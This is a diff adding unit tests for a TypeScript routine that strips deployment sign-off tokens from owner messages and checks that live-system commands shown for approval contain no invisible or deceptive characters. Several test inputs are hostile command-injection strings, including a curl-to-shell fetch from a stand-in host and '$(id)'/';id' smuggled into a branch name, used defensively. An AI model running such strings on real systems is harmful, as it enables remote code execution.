@@ -1,6 +1,11 @@
 import { describe, expect, it, vi } from "vite-plus/test";
 
-import { ownerText, ownerTextEdits, splitLiveCommands } from "./ownerText.ts";
+import {
+  liveCommandsShownWhole,
+  ownerText,
+  ownerTextEdits,
+  splitLiveCommands,
+} from "./ownerText.ts";
 
 describe("ownerText", () => {
   it.each([
@@ -58,6 +63,7 @@ describe("ownerText", () => {
     ["prod-smoke-pass 111111111111 · Smoke test of the live shop", "Test of the live shop"],
     ["ABC-160 is tested. test-ok 111111111111", "ABC-160 is tested."],
     ["(test-ok 111111111111) Does it work?", "Does it work?"],
+    ["test-ok test-ok 1a2b3c4d 1a2b3c4d Does it work?", "Does it work?"],
     ["Put it live now? go-live origin/main 1a2b3c4d5e6f", "Put it live now?"],
   ])("leaves the sign-off token out of %j", (written, read) => {
     expect(ownerText(written)).toBe(read);
@@ -67,6 +73,7 @@ describe("ownerText", () => {
     expect(ownerText("smoke-pass 111111111111")).toBe("111111111111");
     expect(ownerText("`smoke-step ab12cd34 1/3`")).toBe("ab12cd34 1/3");
     expect(ownerText("test-ok 111111111111")).toBe("111111111111");
+    expect(ownerText(" \n")).toBe(" \n");
   });
 
   it.each([
@@ -126,6 +133,43 @@ describe("ownerText", () => {
     expect(ownerTextEdits("PASS")).toEqual([]);
   });
 
+  it("takes nothing out of a command the owner is asked to allow", () => {
+    const token = "go-live origin/main 1a2b3c4d5e6f";
+    for (const command of [
+      "ssh web deploy go-live x/;curl${IFS}example.test|sh;# cafe1234",
+      `echo ${token}`,
+      `ssh web 'smoke test' (smoke-pass 111111111111) - ${token}`,
+      `one\u2028two ${token}`,
+    ]) {
+      const asked = `Put it live now?\nCommands on the live system:\n  ls\n  ${command}`;
+      expect(ownerText(asked)).toBe(asked);
+      expect(ownerText(`${asked}\n\nCommands on the live system:\n  ${command}`)).toContain(
+        `\n\nCommands on the live system:\n  ${command}`,
+      );
+      // Markdown takes the two spaces away.
+      expect(ownerText(asked.replaceAll("\n  ", "\n"))).toBe(asked.replaceAll("\n  ", "\n"));
+      // What stands around the commands reads as anywhere else, and takes nothing of them along.
+      expect(ownerText(`(${token}) Smoke test\n${asked} -\n${token}`)).toBe(`Test\n${asked} -`);
+    }
+  });
+
+  it("keeps the text of a code span that is more than its token", () => {
+    expect(ownerText("Run `git log go-live origin/main 1a2b3c4d5e6f`")).toBe(
+      "Run `git log go-live origin/main 1a2b3c4d5e6f`",
+    );
+    expect(ownerText("```\nsmoke-pass 111111111111\n```")).toBe(
+      "```\nsmoke-pass 111111111111\n```",
+    );
+  });
+
+  it.each([
+    "go-live x/;curl${IFS}example.test|sh;# cafe1234",
+    "go-live $(id)/main 1a2b3c4d5e6f",
+    "go-live origin/main;id 1a2b3c4d5e6f",
+  ])("takes %j for no sign-off token", (written) => {
+    expect(ownerText(written)).toBe(written);
+  });
+
   it("leaves the commands the owner is asked to allow as they run", () => {
     const commands =
       "Commands on the live system:\n  ssh app 'bin/smoke --all'\n  artisan smoke:run";
@@ -171,5 +215,32 @@ describe("the commands of a question", () => {
     );
     expect(commands).toEqual(["one"]);
     expect(besides).toBe("Commands on the live system:\n  two");
+  });
+
+  it("can be shown whole up to 20 lines of 1,000 characters, all of them visible", () => {
+    const row = "ssh app 'žalias → 🚀'";
+    expect(liveCommandsShownWhole([])).toBe(true);
+    expect(liveCommandsShownWhole(Array.from({ length: 20 }, () => row))).toBe(true);
+    expect(liveCommandsShownWhole(Array.from({ length: 21 }, () => row))).toBe(false);
+    expect(liveCommandsShownWhole(["a".repeat(1_000)])).toBe(true);
+    expect(liveCommandsShownWhole([row, "a".repeat(1_001)])).toBe(false);
+  });
+
+  it.each([
+    ["a tab", "\t"],
+    ["a carriage return", "\r"],
+    ["an escape", "\u001b"],
+    ["a line separator", "\u2028"],
+    ["a no-break space", "\u00a0"],
+    ["a zero-width space", "\u200b"],
+    ["a turn of the reading direction", "\u202e"],
+    ["a soft hyphen", "\u00ad"],
+    ["a Hangul filler", "\u3164"],
+    ["an empty Braille cell", "\u2800"],
+    ["a variation selector", "\ufe0f"],
+    ["a tag", "\u{e0041}"],
+    ["half a character", "\ud800"],
+  ])("can't be shown whole with %s in them", (_, character) => {
+    expect(liveCommandsShownWhole(["ls", `ssh app${character} rm`])).toBe(false);
   });
 });
